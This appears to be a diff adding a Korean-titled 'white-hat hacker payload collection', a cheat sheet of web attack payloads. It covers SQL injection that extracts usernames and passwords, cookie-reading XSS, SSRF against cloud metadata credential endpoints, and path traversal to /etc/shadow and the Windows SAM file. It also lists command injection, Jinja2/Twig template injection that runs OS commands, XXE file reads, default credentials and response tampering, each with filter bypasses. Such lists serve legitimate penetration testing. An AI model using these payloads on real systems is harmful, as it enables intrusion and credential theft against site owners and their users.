@@ -1,0 +1,246 @@
+# ============================================
+# 화이트해커 페이로드 모음
+# ============================================
+
+# --------------------------------------------
+# SQL INJECTION
+# --------------------------------------------
+
+# 기본 탐지
+'
+''
+"
+""
+`
+' OR '1'='1
+' OR '1'='1'--
+' OR '1'='1'/*
+" OR "1"="1
+') OR ('1'='1
+1' OR '1'='1' --
+admin'--
+admin' #
+
+# UNION 기반
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT NULL,NULL,NULL--
+' UNION SELECT 1,2,3--
+' UNION SELECT username,password FROM users--
+' UNION SELECT table_name,NULL FROM information_schema.tables--
+
+# 에러 기반
+' AND 1=CONVERT(int,(SELECT TOP 1 username FROM users))--
+' AND extractvalue(1,concat(0x7e,(SELECT version())))--
+
+# Blind (Boolean)
+' AND 1=1--
+' AND 1=2--
+' AND SUBSTRING(username,1,1)='a'--
+' AND (SELECT COUNT(*) FROM users)>0--
+
+# Blind (Time)
+' AND SLEEP(5)--
+' AND (SELECT SLEEP(5))--
+'; WAITFOR DELAY '0:0:5'--
+' AND pg_sleep(5)--
+
+# 필터 우회
+'/**/OR/**/1=1--
+' /*!50000OR*/ 1=1--
+' oR 1=1--
+'||'1'='1
+' UNION%0ASELECT%0A1,2,3--
+
+
+# --------------------------------------------
+# XSS (Cross-Site Scripting)
+# --------------------------------------------
+
+# 기본
+<script>alert(1)</script>
+<script>alert(document.domain)</script>
+<script>alert(document.cookie)</script>
+
+# 이벤트 핸들러
+<img src=x onerror=alert(1)>
+<svg onload=alert(1)>
+<body onload=alert(1)>
+<input onfocus=alert(1) autofocus>
+<marquee onstart=alert(1)>
+<video><source onerror=alert(1)>
+<audio src=x onerror=alert(1)>
+<details open ontoggle=alert(1)>
+<iframe onload=alert(1)>
+
+# 필터 우회
+<ScRiPt>alert(1)</ScRiPt>
+<script>alert`1`</script>
+<script>alert(String.fromCharCode(88,83,83))</script>
+<img src=x onerror="alert(1)">
+<img src=x onerror='alert(1)'>
+<svg/onload=alert(1)>
+<svg onload=alert(1)//
+<IMG """><SCRIPT>alert(1)</SCRIPT>">
+
+# 인코딩
+<script>alert&#40;1&#41;</script>
+<img src=x onerror=\u0061lert(1)>
+<a href="javascript:alert(1)">click</a>
+<a href="javascript&#58;alert(1)">click</a>
+
+# DOM XSS
+javascript:alert(1)
+data:text/html,<script>alert(1)</script>
+"><script>alert(1)</script>
+'><script>alert(1)</script>
+
+
+# --------------------------------------------
+# SSRF (Server-Side Request Forgery)
+# --------------------------------------------
+
+# 내부 주소
+http://127.0.0.1
+http://localhost
+http://127.0.0.1:22
+http://127.0.0.1:3306
+http://127.0.0.1:6379
+http://0.0.0.0
+
+# 내부 네트워크
+http://192.168.0.1
+http://192.168.1.1
+http://10.0.0.1
+http://172.16.0.1
+
+# 클라우드 메타데이터
+http://169.254.169.254/
+http://169.254.169.254/latest/meta-data/
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+http://metadata.google.internal/computeMetadata/v1/
+
+# 필터 우회
+http://2130706433            # 127.0.0.1 10진수
+http://0x7f000001            # 127.0.0.1 16진수
+http://0177.0.0.1            # 127.0.0.1 8진수
+http://127.1
+http://127.0.1
+http://[::1]
+http://[::ffff:127.0.0.1]
+http://①②⑦.⓪.⓪.①
+http://127.0.0.1.nip.io
+
+
+# --------------------------------------------
+# PATH TRAVERSAL
+# --------------------------------------------
+
+../
+../../
+../../../
+../../../../
+../../../../../
+....//....//
+..%2f..%2f
+%2e%2e%2f
+%2e%2e/
+..%252f
+..\/
+..;/
+
+# 파일 타겟
+../../../etc/passwd
+../../../etc/shadow
+../../../etc/hosts
+../../../windows/system32/config/sam
+..\..\..\..\windows\system32\config\sam
+
+
+# --------------------------------------------
+# COMMAND INJECTION
+# --------------------------------------------
+
+; id
+| id
+|| id
+& id
+&& id
+`id`
+$(id)
+; ls -la
+| cat /etc/passwd
+|| whoami
+`whoami`
+$(whoami)
+
+# 필터 우회
+;i'd'
+|i"d"
+||i\d
+;{id}
+;i$()d
+
+
+# --------------------------------------------
+# SSTI (Server-Side Template Injection)
+# --------------------------------------------
+
+# 탐지
+{{7*7}}
+${7*7}
+<%= 7*7 %>
+#{7*7}
+*{7*7}
+{{config}}
+{{self}}
+
+# Jinja2
+{{config.items()}}
+{{''.__class__.__mro__[1].__subclasses__()}}
+{{config.__class__.__init__.__globals__['os'].popen('id').read()}}
+
+# Twig
+{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}
+
+
+# --------------------------------------------
+# XXE (XML External Entity)
+# --------------------------------------------
+
+<?xml version="1.0"?>
+<!DOCTYPE foo [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<foo>&xxe;</foo>
+
+<?xml version="1.0"?>
+<!DOCTYPE foo [
+  <!ENTITY xxe SYSTEM "http://127.0.0.1/">
+]>
+<foo>&xxe;</foo>
+
+
+# --------------------------------------------
+# AUTHENTICATION BYPASS
+# --------------------------------------------
+
+# 기본 계정
+admin:admin
+admin:password
+admin:123456
+root:root
+test:test
+guest:guest
+
+# SQL 인증 우회
+admin'--
+admin' #
+' OR 1=1--
+' OR '1'='1
+admin' OR '1'='1
+") OR ("1"="1
+
+# 응답 조작
+{"success":false} → {"success":true}
+{"role":"user"} → {"role":"admin"}
